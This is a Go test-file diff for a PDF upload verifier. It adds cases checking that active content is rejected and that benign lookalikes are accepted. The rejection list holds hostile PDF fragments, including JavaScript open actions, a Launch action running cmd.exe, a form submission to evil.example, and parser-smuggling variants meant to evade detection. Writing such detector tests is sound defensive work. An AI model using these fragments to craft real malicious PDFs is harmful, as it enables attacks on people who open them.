@@ -16,18 +16,21 @@ func TestVerify_RejectsPDFActiveContent(t *testing.T) {
 	t.Parallel()
 
 	cases := map[string]string{
-		"javascript open action": "/Type /Catalog /OpenAction << /S /JavaScript /JS (app.alert(1)) >>",
-		"launch action":          "/Type /Catalog /OpenAction << /S /Launch /F (cmd.exe) >>",
-		"additional action js":   "/Type /Page /AA << /O << /S /JS /JS (x) >> >>",
-		"hex-escaped name":       "/Type /Catalog /OpenAction << /S /J#61vaScript /JS (x) >>",
-		"embedded file":          "/Type /EmbeddedFile /Length 10",
-		"embedded files tree":    "/Names << /EmbeddedFiles 2 0 R >>",
-		"rich media":             "/Subtype /RichMedia",
-		"xfa form":               "/AcroForm << /XFA 3 0 R >>",
-		"submit form":            "/A << /S /SubmitForm /F (http://evil.example/) >>",
-		"import data":            "/A << /S /ImportData /F (x.fdf) >>",
-		"embedded goto":          "/A << /S /GoToE /T << /R /C /N (x) >> >>",
-		"name at end of file":    "/Type /Catalog >>\n/JavaScript",
+		"javascript open action":  "/Type /Catalog /OpenAction << /S /JavaScript /JS (app.alert(1)) >>",
+		"launch action":           "/Type /Catalog /OpenAction << /S /Launch /F (cmd.exe) >>",
+		"additional action js":    "/Type /Page /AA << /O << /S /JS /JS (x) >> >>",
+		"hex-escaped name":        "/Type /Catalog /OpenAction << /S /J#61vaScript /JS (x) >>",
+		"embedded file":           "/Type /EmbeddedFile /Length 10",
+		"embedded files tree":     "/Names << /EmbeddedFiles 2 0 R >>",
+		"rich media":              "/Subtype /RichMedia",
+		"xfa form":                "/AcroForm << /XFA 3 0 R >>",
+		"submit form":             "/A << /S /SubmitForm /F (http://evil.example/) >>",
+		"import data":             "/A << /S /ImportData /F (x.fdf) >>",
+		"embedded goto":           "/A << /S /GoToE /T << /R /C /N (x) >> >>",
+		"name at end of file":     "/Type /Catalog >>\n/JavaScript",
+		"comment smuggled paren":  "% (\n/Type /Catalog /OpenAction << /S /JavaScript /JS (x) >>",
+		"unclosed paren smuggle":  "(\n/Type /Catalog /OpenAction << /S /JavaScript /JS (x) >>",
+		"escaped backslash close": "/Title (foo\\\\) /OpenAction << /S /JavaScript >>",
 	}
 	for name, body := range cases {
 		_, err := Verify(pdfWith(body), "application/pdf")
@@ -43,6 +46,9 @@ func TestVerify_AcceptsOrdinaryPDFs(t *testing.T) {
 	benign := map[string]string{
 		"fit-page open action": "/Type /Catalog /OpenAction [3 0 R /Fit] /Pages 2 0 R",
 		"uri link":             "/Type /Annot /Subtype /Link /A << /S /URI /URI (https://example.com) >>",
+		"uri with js path":     "/Type /Annot /Subtype /Link /A << /S /URI /URI (https://developer.mozilla.org/en-US/docs/Web/JavaScript) >>",
+		"text with js slash":   "/Title (Skills: TypeScript/JavaScript, React/JS \\(v19\\) (nested))",
+		"comment with js word": "% /JavaScript /Launch\n/Type /Catalog",
 		"lookalike names":      "/JSON /JavaScriptX /Launcher /XFAB /JS#ZZ /Font /Helvetica",
 		"long name":            "/" + strings.Repeat("A", 40) + "JavaScript /Type /Catalog",
 		"trailing hash":        "/Type /Catalog /Name#4",
